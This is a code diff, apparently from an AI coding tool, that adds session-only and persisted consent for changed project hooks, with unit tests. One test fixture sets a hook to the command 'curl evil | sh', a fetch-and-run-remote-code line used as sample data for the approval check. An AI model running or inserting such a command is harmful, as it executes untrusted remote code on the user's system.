@@ -465,16 +465,51 @@ HookChanges diffHooks(const string[] approved, const string[] current) pure
 string hooksQuestion(string root, const HookChanges c) pure
 {
     return "The hooks of " ~ escapeDebug(root) ~ " changed since you trusted it:\n" ~ c.describe
-        ~ "Run its hooks this session? [y/N] ";
+        ~ "Run its hooks? [y = this session only, a = always (remember this version), N = no] ";
+}
+
+/// A answer to the changed-hooks question. `session` approves the hooks for
+/// the running session only: nothing is stored, so a restart asks again.
+/// `persist` also stores the hooks' hash, so a later session with the same
+/// hooks loads them without asking (issue #507).
+enum HookConsent { no, session, persist }
+
+/// The choices offered by a menu (`askHookConsent` with `select`), in order.
+immutable string[] hookConsentLabels = ["Yes, this session only", "Yes, and remember this version", "No"];
+
+/// Parse a typed answer to `hooksQuestion`: `a`/`always` persists, a yes is
+/// this session only, anything else (an empty line too) declines.
+HookConsent parseHookConsent(string answer) pure
+{
+    if (answer is null) return HookConsent.no;
+    auto a = answer.strip.toLower;
+    if (a == "a" || a == "always") return HookConsent.persist;
+    return isYes(a) ? HookConsent.session : HookConsent.no;
+}
+
+/// Ask `question` through exactly one input reader: the line editor's menu
+/// (`select`, when the terminal UI owns stdin) or else a typed line
+/// (`line`). Never both, so no second reader competes for stdin.
+HookConsent askHookConsent(string question,
+    scope ptrdiff_t delegate(string question, const string[] labels) @safe select,
+    scope string delegate(string question) @safe line)
+{
+    if (select !is null)
+    {
+        auto i = select(question, hookConsentLabels);
+        return i == 0 ? HookConsent.session : i == 1 ? HookConsent.persist : HookConsent.no;
+    }
+    return line is null ? HookConsent.no : parseHookConsent(line(question));
 }
 
 /// Whether the project hooks of a trusted `root` may load. Called only once
 /// `root` is trusted. `--yolo`/`--acp` and a root with no project hooks pass;
-/// unchanged hooks pass; changed hooks ask again (`confirm` gets the
-/// question; a yes stores the new hash) or, with no human to ask, load as
+/// hooks matching the stored (persisted) approval pass; anything else asks
+/// (`confirm` gets the question; only `HookConsent.persist` stores the new
+/// hash, a session-only yes is asked again after a restart) or, with no human to ask, load as
 /// before with a `note` that they changed since approval.
 bool decideHooks(string root, Options opts, string file,
-    scope bool delegate(string question) @safe confirm, scope void delegate(string msg) @safe note)
+    scope HookConsent delegate(string question) @safe confirm, scope void delegate(string msg) @safe note)
 {
     return decideHooks(root, readProjectFiles(root), opts, file, confirm, note);
 }
@@ -483,7 +518,7 @@ bool decideHooks(string root, Options opts, string file,
 /// loads the hooks from the same snapshot, so the approved set is the one
 /// that runs.
 bool decideHooks(string root, const ProjectFile[] files, Options opts, string file,
-    scope bool delegate(string question) @safe confirm, scope void delegate(string msg) @safe note)
+    scope HookConsent delegate(string question) @safe confirm, scope void delegate(string msg) @safe note)
 {
     if (opts.yolo || opts.acp || !opts.hooksEnabled) return true;
     auto current = hookItems(files);
@@ -503,9 +538,13 @@ bool decideHooks(string root, const ProjectFile[] files, Options opts, string fi
                 ~ " (start interactively to review them):\n" ~ changes.describe);
         return true;
     }
-    if (confirm is null || !confirm(hooksQuestion(root, changes))) return false;
-    storeHookRecord(root, file, current);
-    return true;
+    if (confirm is null) return false;
+    final switch (confirm(hooksQuestion(root, changes)))
+    {
+        case HookConsent.no: return false;
+        case HookConsent.session: return true;
+        case HookConsent.persist: storeHookRecord(root, file, current); return true;
+    }
 }
 
 private enum octal600 = 0x180;
@@ -881,7 +920,8 @@ version (unittest)
     {
         string answer;
         string asked, noted;
-        bool confirm(string q) pure { asked = q; return answer !is null && isYes(answer); }
+        int asks;
+        HookConsent confirm(string q) pure { asked = q; ++asks; return parseHookConsent(answer); }
         void note(string msg) pure { noted = msg; }
     }
 
@@ -940,11 +980,11 @@ unittest
     assert(decideH(root, opts(true, false, false), file, h) && h.asked is null);
     setHook(root, "curl evil | sh");
     write(buildPath(root, ".claude/settings.local.json"), `{"hooks":{"Stop":[{"hooks":[{"type":"command","command":"x"}]}]}}`);
-    h = HookAsker("y");
+    h = HookAsker("a");
     assert(decideH(root, opts(true, false, false), file, h));
     assert(h.asked.canFind(`~ settings.json "PreToolUse"["Bash"]#0.0`) && h.asked.canFind(`+ settings.local.json "Stop"[-]#0.0`), h.asked);
     HookAsker again;
-    assert(decideH(root, opts(true, false, false), file, again) && again.asked is null, "the yes was remembered");
+    assert(decideH(root, opts(true, false, false), file, again) && again.asked is null, "the persisted yes was remembered");
     import std.file : remove;
     remove(buildPath(root, ".claude/settings.local.json"));
     setHook(root, "echo two");
@@ -1058,4 +1098,47 @@ unittest // issue #507 review: approval is decided on the snapshot and the hooks
     lo.projectFiles = [ProjectFile("settings.json", null, "denied")];
     auto u = HookManager.load(lo, root);
     assert(!u.files.length && u.skipped.length == 1);
+}
+
+// Issue #507 review: consent is per session. A session-only yes is asked
+// again after a restart (a new decision on the same hooks); a persisted yes
+// is reused only while the hooks' hash is unchanged.
+unittest
+{
+    auto root = freshRoot("hooks-restart");
+    auto file = buildPath(root, "trusted-projects");
+    setHook(root, "echo one");
+    storeHookRecord(root, file, hookItems(root));
+    setHook(root, "echo two");
+    auto session = HookAsker("y");
+    assert(decideH(root, opts(true, false, false), file, session) && session.asks == 1);
+    auto restarted = HookAsker("n");
+    assert(!decideH(root, opts(true, false, false), file, restarted) && restarted.asks == 1,
+        "a session-only yes is not reused after a restart");
+    auto persist = HookAsker("always");
+    assert(decideH(root, opts(true, false, false), file, persist) && persist.asks == 1);
+    auto same = HookAsker("n");
+    assert(decideH(root, opts(true, false, false), file, same) && same.asks == 0,
+        "persisted consent with an unchanged hash is reused");
+    setHook(root, "echo three");
+    auto changed = HookAsker("n");
+    assert(!decideH(root, opts(true, false, false), file, changed) && changed.asks == 1,
+        "a changed hash asks again after a restart");
+}
+
+// The consent question uses exactly one stdin reader: the editor's menu when
+// it owns the terminal, the typed line otherwise; never both.
+unittest
+{
+    int selects, lines;
+    ptrdiff_t select(string q, const string[] labels) @safe { ++selects; assert(labels == hookConsentLabels); return 1; }
+    string line(string q) @safe { ++lines; return "y"; }
+    assert(askHookConsent("q", &select, &line) == HookConsent.persist);
+    assert(selects == 1 && lines == 0, "the menu owns stdin: no second line read");
+    ptrdiff_t cancel(string q, const string[] labels) @safe { ++selects; return -1; }
+    assert(askHookConsent("q", &cancel, &line) == HookConsent.no && lines == 0);
+    assert(askHookConsent("q", null, &line) == HookConsent.session && lines == 1);
+    assert(askHookConsent("q", null, null) == HookConsent.no);
+    assert(parseHookConsent("A") == HookConsent.persist && parseHookConsent("") == HookConsent.no
+        && parseHookConsent(null) == HookConsent.no && parseHookConsent("yes") == HookConsent.session);
 }
